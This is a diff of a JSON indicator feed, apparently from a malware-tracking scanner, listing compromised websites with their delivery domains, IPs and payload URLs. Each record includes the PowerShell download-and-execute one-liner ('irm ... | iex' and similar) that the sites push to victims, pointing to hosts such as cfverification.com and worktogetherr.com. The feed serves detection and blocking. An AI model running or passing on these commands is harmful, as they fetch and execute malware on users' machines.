@@ -1,5 +1,216 @@
 [
   {
+    "UrlDomain": "bihatun.com.tr",
+    "DeliveryUrl": [
+      "worktogetherr.com"
+    ],
+    "PayloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "IP": [
+      "188.114.97.0"
+    ],
+    "Related": [
+      {
+        "Value": "https://telegra.ph/cara-membaca-tanda-tanda-slot-gacor-panduan-memahami-volatilitas-hit-frequency-dan-psikologi-bermain-slot777-serta-slot88-11-02",
+        "Type": "Reference"
+      },
+      {
+        "Value": "ocaoaooaevcian.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "ReportId": "cmxdw6hx3027w0omlwz4yslb6",
+    "ScannedAt": "2026-12-07T23:18:58.190000+00:00"
+  },
+  {
+    "UrlDomain": "turgutluevdenevenakliyat.com.tr",
+    "DeliveryUrl": [
+      "worktogetherr.com"
+    ],
+    "PayloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "IP": [
+      "104.21.33.177"
+    ],
+    "Related": [
+      {
+        "Value": "ocaoaooaevcian.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "ReportId": "cmxdw2b6h025i0omlosxczp8z",
+    "ScannedAt": "2026-12-07T23:15:42.819000+00:00"
+  },
+  {
+    "UrlDomain": "tuzlukcu-haber.cyou",
+    "DeliveryUrl": [
+      "workbrfr.com",
+      "cloudfire.cfd"
+    ],
+    "PayloadUrl": [
+      "https://cloudfire.cfd/E4hhntwoajSTjoCw=b09b184a25e0c990"
+    ],
+    "IP": [
+      "188.114.96.0"
+    ],
+    "Related": [
+      {
+        "Value": "https://workbrfr.com/api.php?s=8f137864b2f1fb21ec05e36ca976c7c15e57e82806022d29&amp;_v=29944755",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'https://cloudfire[.]cfd/E4hhntwoajSTjoCw=b09b184a25e0c990' | iex;",
+    "ResolvedDownloadUrl": [
+      "https://cloudfire.cfd/E4hhntwoajSTjoCw=b09b184a25e0c990"
+    ],
+    "ReportId": "cmxdw26cr024o0omle0ubevga",
+    "ScannedAt": "2026-12-07T23:15:36.572000+00:00"
+  },
+  {
+    "UrlDomain": "rsn.kiitincubator.in",
+    "DeliveryUrl": [
+      "browse-gh-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://browse-gh-codes.beer/e0c1a73f8dde3c08"
+    ],
+    "IP": [
+      "104.21.14.187"
+    ],
+    "Related": [
+      {
+        "Value": "https://browse-gh-codes.beer/api.php?s=8402fb1338daab6a166e91aa8c92a20798acfa98fb75c5a2&amp;_v=29944743",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'browse-gh-codes.beer/e0c1a73f8dde3c08'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://browse-gh-codes.beer/e0c1a73f8dde3c08"
+    ],
+    "ReportId": "cmxdvp2sz023i0oml1yuppxyx",
+    "ScannedAt": "2026-12-07T23:05:25.432000+00:00"
+  },
+  {
+    "UrlDomain": "gve.emb.mybluehost.me",
+    "DeliveryUrl": [
+      "mtl-logistics.com"
+    ],
+    "PayloadUrl": [
+      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
+    ],
+    "IP": [],
+    "Related": [
+      {
+        "Value": "www.mtl-logistics.com",
+        "Type": "Hostname"
+      },
+      {
+        "Value": "https://www.mtl-logistics.com/wp-content/themes/enigma/style.css",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://www.mtl-logistics.com/feed/",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://www.mtl-logistics.com/comments/feed/",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://www.mtl-logistics.com/wp-content/plugins/contact-form-7/includes/css/styles.css?ver=5.9.5",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://www.mtl-logistics.com/wp-content/themes/enigma/css/bootstrap.css?ver=7.0.9",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://www.mtl-logistics.com/wp-content/themes/enigma/css/default.css?ver=7.0.9",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://www.mtl-logistics.com/wp-content/themes/enigma/css/enigma-theme.css?ver=7.0.9",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://www.mtl-logistics.com/wp-content/themes/enigma/css/media-responsive.css?ver=7.0.9",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://www.mtl-logistics.com/wp-content/themes/enigma/css/animations.css?ver=7.0.9",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://www.mtl-logistics.com/wp-content/themes/enigma/css/theme-animtae.css?ver=7.0.9",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://www.mtl-logistics.com/wp-content/themes/enigma/css/font-awesome-4.7.0/css/font-awesome.css?ver=7.0.9",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://www.mtl-logistics.com/wp-content/themes/enigma/css/photobox.css?ver=7.0.9",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://www.mtl-logistics.com/wp-includes/js/jquery/jquery.min.js?ver=3.7.1",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://www.mtl-logistics.com/wp-includes/js/jquery/jquery-migrate.min.js?ver=3.4.1",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://www.mtl-logistics.com/wp-content/themes/enigma/js/menu.js?ver=7.0.9",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://www.mtl-logistics.com/wp-content/themes/enigma/js/bootstrap.js?ver=7.0.9",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://www.mtl-logistics.com/wp-content/themes/enigma/js/enigma_theme_script.js?ver=7.0.9",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://www.mtl-logistics.com/wp-content/themes/enigma/js/caroufredsel-6.2.1/jquery.caroufredsel-6.2.1.js?ver=7.0.9",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://www.mtl-logistics.com/wp-content/themes/enigma/js/caroufredsel-6.2.1/caroufredsel-element.js?ver=7.0.9",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://www.mtl-logistics.com/wp-content/themes/enigma/js/jquery.photobox.js?ver=7.0.9",
+        "Type": "Reference"
+      },
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
+    ],
+    "ReportId": "cmxdvncfo02270omlsdkaabms",
+    "ScannedAt": "2026-12-07T23:04:04.573000+00:00"
+  },
+  {
     "UrlDomain": "electricistaslanzarote.com",
     "DeliveryUrl": [
       "worktogetherr.com"
@@ -9307,108 +9518,5 @@
     ],
     "ReportId": "cmx12cuky053b0omluxgkznzj",
     "ScannedAt": "2026-11-28T23:50:51.922000+00:00"
-  },
-  {
-    "UrlDomain": "olbiacommunityhub.it",
-    "DeliveryUrl": [
-      "cfverification.com"
-    ],
-    "PayloadUrl": [
-      "https://cfverification.com/8pchkbdes5/a9e0b4d731d02e3f",
-      "https://olbiacommunityhub.it/"
-    ],
-    "IP": [
-      "46.28.0.52"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://cfverification[.]com/8pchkbdes5/a9e0b4d731d02e3f')|iex",
-    "ResolvedDownloadUrl": [
-      "https://cfverification.com/8pchkbdes5/a9e0b4d731d02e3f"
-    ],
-    "ReportId": "cmx11k8hk04yc0omlybs7rvx7",
-    "ScannedAt": "2026-11-28T23:28:36.865000+00:00"
-  },
-  {
-    "UrlDomain": "cubangovidros.com.br",
-    "DeliveryUrl": [
-      "cfverification.com"
-    ],
-    "PayloadUrl": [
-      "https://cfverification.com/8pchkbdes5/6ae84369bb5aa5a7"
-    ],
-    "IP": [
-      "162.241.203.20"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://cfverification[.]com/8pchkbdes5/6ae84369bb5aa5a7')|iex",
-    "ResolvedDownloadUrl": [
-      "https://cfverification.com/8pchkbdes5/6ae84369bb5aa5a7"
-    ],
-    "ReportId": "cmx10ua6h04h80omlb4mxomfq",
-    "ScannedAt": "2026-11-28T23:08:26.051000+00:00"
-  },
-  {
-    "UrlDomain": "kovex-vb.sk",
-    "DeliveryUrl": [
-      "cfverification.com"
-    ],
-    "PayloadUrl": [
-      "https://cfverification.com/8pchkbdes5/0273032ccfc498f2"
-    ],
-    "IP": [
-      "37.9.175.156"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://cfverification[.]com/8pchkbdes5/0273032ccfc498f2')|iex",
-    "ResolvedDownloadUrl": [
-      "https://cfverification.com/8pchkbdes5/0273032ccfc498f2"
-    ],
-    "ReportId": "cmx10s1q904eg0oml2v1kaqd6",
-    "ScannedAt": "2026-11-28T23:06:41.789000+00:00"
-  },
-  {
-    "UrlDomain": "epimoule.com",
-    "DeliveryUrl": [
-      "cfverification.com"
-    ],
-    "PayloadUrl": [
-      "https://cfverification.com/8pchkbdes5/67416cd003c63d88"
-    ],
-    "IP": [
-      "51.210.181.194"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://cfverification[.]com/8pchkbdes5/67416cd003c63d88')|iex",
-    "ResolvedDownloadUrl": [
-      "https://cfverification.com/8pchkbdes5/67416cd003c63d88"
-    ],
-    "ReportId": "cmx10qebv04cx0omllurpktg3",
-    "ScannedAt": "2026-11-28T23:05:24.733000+00:00"
-  },
-  {
-    "UrlDomain": "unitedtransport.co.in",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "46.28.45.202"
-    ],
-    "Related": [
-      {
-        "Value": "https://codes-veri.beer/b0d21e478c58debc",
-        "Type": "payload download"
-      },
-      {
-        "Value": "https://codes-veri.beer/api.php?s=05eba1c31d40ace2c6cfb4801839c576e960a14858198764&amp;_v=29931782",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'codes-veri.beer/b0d21e478c58debc'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/b0d21e478c58debc"
-    ],
-    "ReportId": "cmx10nxpq04ap0omlbdjydasj",
-    "ScannedAt": "2026-11-28T23:03:29.963000+00:00"
   }
 ]
